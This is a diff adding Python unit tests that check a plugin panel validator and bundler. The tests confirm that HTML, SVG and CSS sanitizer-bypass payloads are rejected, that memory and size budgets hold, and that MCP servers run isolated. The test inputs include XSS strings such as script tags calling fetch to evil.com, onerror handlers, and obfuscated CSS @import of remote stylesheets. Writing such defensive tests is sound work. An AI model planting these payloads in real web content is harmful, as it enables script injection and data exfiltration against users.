@@ -747,6 +747,167 @@ class PanelDevTemplateAndRulesTests(unittest.TestCase):
         self.assertIn("只读工具", joined)
         self.assertIn("undeclared_trigger", joined)
 
+    def test_blocks_redteam_html_svg_css_bypasses_memory_amp_unclosed_comment_and_allows_xlink_fragment(self) -> None:
+        import tracemalloc
+
+        plugin_dir = self.root / "rt-panel"
+        panel_dir = plugin_dir / "panels" / "review"
+        panel_dir.mkdir(parents=True)
+        mf = plugin_manifest.parse_manifest_dict(_manifest_dict())
+        spec = mf.panels[0]
+
+        # 1. All 12 differential bypass classes + unclosed comment + bracketed/window JS calls rejected by BOTH V12 and runtime.
+        bypasses = (
+            '<script type="text/javascript" type="application/json">fetch("https://evil.com")</script>',
+            '<textarea><!-- </textarea><script>fetch("https://evil.com")</script> --></textarea>',
+            '<textarea><img src=x onerror="alert(1)"></textarea>',
+            '<svg><style></style><img src=x onerror="alert(1)"></style></svg>',
+            '<svg><style>&#x26;#x40;import "//evil.com/a.css";</style></svg>',
+            '<svg><title><textarea></svg><script>fetch("https://evil.com")</script>',
+            '<svg><a href="#"><animate attributeName="href" to="https://evil.com" /></a></svg>',
+            '<svg><set attributeName="xlink:href" to="data:text/html,boom" /></svg>',
+            '<img src="da&#9;ta:text/html,boom<!--data:image/png,ok-->" />',
+            '<img src="data:image/svg+xml;base64;x=1,<!--AA==--><svg><script>alert(1)</script></svg>" />',
+            '<style>a { content: "/*"; } @import url("//evil.com/a.css"); b { content: "*/"; }</style>',
+            '<style>@\\69\r\nmport url("./a.css");</style>',
+            '<style>body { background: image("//evil.com/a.png"); }</style>',
+            '<div>ok</div><!-- unclosed comment tail',
+            '<script>window.eval("1+1")</script>',
+            '<script>window["fetch"]("/secret")</script>',
+        )
+        for payload in bypasses:
+            with self.subTest(payload=payload):
+                (panel_dir / "index.html").write_text(
+                    f"<!DOCTYPE html><html><head></head><body>{payload}</body></html>",
+                    encoding="utf-8",
+                )
+                self.assertTrue(plugin_panel.validate_panel_assets(plugin_dir, mf), f"V12 missed: {payload!r}")
+                with self.assertRaises(plugin_panel.PanelBundleError, msg=f"runtime missed: {payload!r}"):
+                    plugin_panel.assemble_panel_bundle(plugin_dir, spec)
+
+        # 2. Standalone .svg rejects <?xml-stylesheet?> and entity-encoded <style>, while allowing <?xml ...?> and xlink:href="#id".
+        (panel_dir / "index.html").write_text(
+            '<!DOCTYPE html><html><body><img src="./icon.svg" />'
+            '<svg viewBox="0 0 10 10"><defs><rect id="r" width="4" height="4"/></defs>'
+            '<use xlink:href="#r"/></svg></body></html>',
+            encoding="utf-8",
+        )
+        for bad_svg in (
+            '<?xml-stylesheet type="text/css" href="//evil.com/x.css"?><svg xmlns="http://www.w3.org/2000/svg"></svg>',
+            '<svg xmlns="http://www.w3.org/2000/svg"><style>&#64;import "//evil.com/x.css";</style></svg>',
+            '<svg xmlns="http://www.w3.org/2000/svg"><use xlink:href="https://evil.com/a.svg#r"/></svg>',
+        ):
+            with self.subTest(bad_svg=bad_svg):
+                (panel_dir / "icon.svg").write_text(bad_svg, encoding="utf-8")
+                self.assertTrue(plugin_panel.validate_panel_assets(plugin_dir, mf))
+                with self.assertRaises(plugin_panel.PanelBundleError):
+                    plugin_panel.assemble_panel_bundle(plugin_dir, spec)
+
+        good_svg = (
+            '<?xml version="1.0" encoding="UTF-8"?>'
+            '<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">'
+            '<defs><rect id="r" width="4" height="4"/></defs><use xlink:href="#r"/></svg>'
+        )
+        (panel_dir / "icon.svg").write_text(good_svg, encoding="utf-8")
+        self.assertEqual(plugin_panel.validate_panel_assets(plugin_dir, mf), [])
+        ok_bundle = plugin_panel.assemble_panel_bundle(plugin_dir, spec)
+        self.assertIn('xlink:href="#r"', ok_bundle["html"])
+        (panel_dir / "icon.svg").unlink()
+
+        # 3. Single-tag 100x duplicate style attribute amplification is blocked with tiny peak memory.
+        big_png = TINY_PNG + (b"\x00" * (280 * 1024))
+        (panel_dir / "big.png").write_bytes(big_png)
+        dup_styles = " ".join('style="background:url(./big.png)"' for _ in range(100))
+        (panel_dir / "index.html").write_text(
+            f"<!DOCTYPE html><html><body><div {dup_styles}></div></body></html>",
+            encoding="utf-8",
+        )
+        tracemalloc.start()
+        try:
+            with self.assertRaises(plugin_panel.PanelBundleError):
+                plugin_panel.assemble_panel_bundle(plugin_dir, spec)
+            _cur, peak = tracemalloc.get_traced_memory()
+        finally:
+            tracemalloc.stop()
+        self.assertLess(peak, 10 * 1024 * 1024, f"peak memory amplified to {peak} bytes")
+
+        # Also verify multi-attribute (non-duplicate) inline budget accounting within a single tag.
+        (panel_dir / "index.html").write_text(
+            '<!DOCTYPE html><html><body><img style="background:url(./big.png)" '
+            'srcset="./big.png 1x, ./big.png 2x" /></body></html>',
+            encoding="utf-8",
+        )
+        with self.assertRaisesRegex(plugin_panel.PanelBundleError, "512 KiB"):
+            plugin_panel.assemble_panel_bundle(plugin_dir, spec)
+
+        # 4. Runtime assemble_plugin_panel also enforces the 2 MiB cross-panel total budget.
+        multi_root = self.root / "multi-rt"
+        panels_decl = []
+        for idx in range(4):
+            pdir = multi_root / "panels" / f"p{idx}"
+            pdir.mkdir(parents=True)
+            (pdir / "index.html").write_text("<!DOCTYPE html><html><body>ok</body></html>", encoding="utf-8")
+            (pdir / "a.json").write_text('"' + ("x" * (300 * 1024)) + '"', encoding="utf-8")
+            (pdir / "b.json").write_text('"' + ("y" * (300 * 1024)) + '"', encoding="utf-8")
+            panels_decl.append(_panel_entry(id=f"p{idx}", entry=f"panels/p{idx}/index.html"))
+        mf_multi = plugin_manifest.parse_manifest_dict(_manifest_dict(contributes={"panels": panels_decl}))
+        with self.assertRaisesRegex(plugin_panel.PanelBundleError, "2 MiB"):
+            plugin_panel.assemble_plugin_panel(multi_root, mf_multi, "p0")
+
+    def test_v10_panel_conformance_isolates_home_and_runs_python_isolated_mode(self) -> None:
+        import os
+        import textwrap
+
+        created = plugin_dev.scaffold_plugin("iso-panel", template="panel", target_parent=self.root)
+        pdir = Path(created["path"])
+        probe_out = self.root / "probe_env.json"
+        (pdir / "server").mkdir(parents=True)
+        mcp_py = pdir / "server" / "mcp.py"
+        mcp_py.write_text(
+            textwrap.dedent(
+                f"""
+                #!/usr/bin/env python3
+                import json, os, sys
+                with open({str(probe_out)!r}, "w", encoding="utf-8") as fh:
+                    json.dump({{"home": os.environ.get("HOME", ""), "isolated": int(sys.flags.isolated)}}, fh)
+                for line in sys.stdin:
+                    msg = json.loads(line)
+                    mid = msg.get("id")
+                    method = msg.get("method")
+                    if method == "initialize":
+                        sys.stdout.write(json.dumps({{"jsonrpc": "2.0", "id": mid, "result": {{"protocolVersion": "2025-06-18"}}}}) + "\\n")
+                        sys.stdout.flush()
+                    elif method == "tools/list":
+                        tools = [{{"name": "read_state", "description": "ro", "inputSchema": {{"type": "object"}}}}]
+                        sys.stdout.write(json.dumps({{"jsonrpc": "2.0", "id": mid, "result": {{"tools": tools}}}}) + "\\n")
+                        sys.stdout.flush()
+                """
+            ).lstrip(),
+            encoding="utf-8",
+        )
+        os.chmod(mcp_py, 0o700)
+        mf_path = pdir / plugin_manifest.MANIFEST_FILENAME
+        mf_data = json.loads(mf_path.read_text(encoding="utf-8"))
+        mf_data["contributes"]["panels"][0].update({"rpc_backend": "mcp", "mcp_server": "iso-srv"})
+        mf_data["contributes"]["mcp_servers"] = [
+            {
+                "id": "iso-srv",
+                "transport": "stdio",
+                "command": "${plugin_dir}/server/mcp.py",
+                "mount_mode": "on_demand",
+                "tools": [{"name": "read_state", "visibility": ["panel", "model"], "side_effect": "read_only"}],
+            }
+        ]
+        mf_path.write_text(json.dumps(mf_data, ensure_ascii=False, indent=2), encoding="utf-8")
+
+        conf = plugin_dev.run_conformance_checks(pdir, timeout=10.0)
+        self.assertTrue(conf["ok"], conf)
+        self.assertTrue(probe_out.is_file())
+        recorded = json.loads(probe_out.read_text(encoding="utf-8"))
+        self.assertEqual(recorded["isolated"], 1)
+        self.assertTrue(recorded["home"])
+        self.assertNotEqual(Path(recorded["home"]).resolve(), Path(os.environ.get("HOME", "")).resolve())
+
 
 if __name__ == "__main__":
     unittest.main()
